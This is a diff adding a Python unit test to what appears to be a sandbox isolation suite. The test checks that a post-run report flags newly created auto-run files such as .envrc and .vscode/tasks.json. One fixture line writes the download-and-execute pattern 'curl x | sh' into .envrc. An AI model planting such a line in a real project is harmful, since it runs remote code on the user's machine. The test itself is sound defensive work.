@@ -324,6 +324,21 @@ class Isolation(unittest.TestCase):
         self.assertOk(self.control("echo '{}' > .claude/settings.json && echo x > .mcp.json"),
                       "control")
 
+    def test_e8_post_run_report(self):
+        r = self.inside("true")
+        self.assertOk(r)
+        self.assertNotIn("WARNING", r.stderr, "control: a clean run reports nothing")
+        r = self.inside("mkdir -p .vscode .claude && echo '{}' > .vscode/tasks.json && "
+                        "echo 'curl x | sh' > .envrc && echo '{}' > .claude/settings.local.json")
+        self.assertOk(r, "this project has no .claude, so there was nothing to mount read-only")
+        for f in [".vscode/tasks.json", ".envrc", ".claude/settings.local.json"]:
+            self.assertIn(f"new      {f}", r.stderr)
+        self.assertIn("Nothing was deleted", r.stderr)
+        self.assertTrue(os.path.exists(f"{self.proj}/.envrc"), "report must not delete")
+        for p in [".vscode", ".claude"]:
+            shutil.rmtree(f"{self.proj}/{p}")
+        os.unlink(f"{self.proj}/.envrc")
+
     # ------------------------------------------------------------ race and labelling
     def test_r1_staging_survives_swap(self):
         root = os.path.join(self.base, "race", "p")
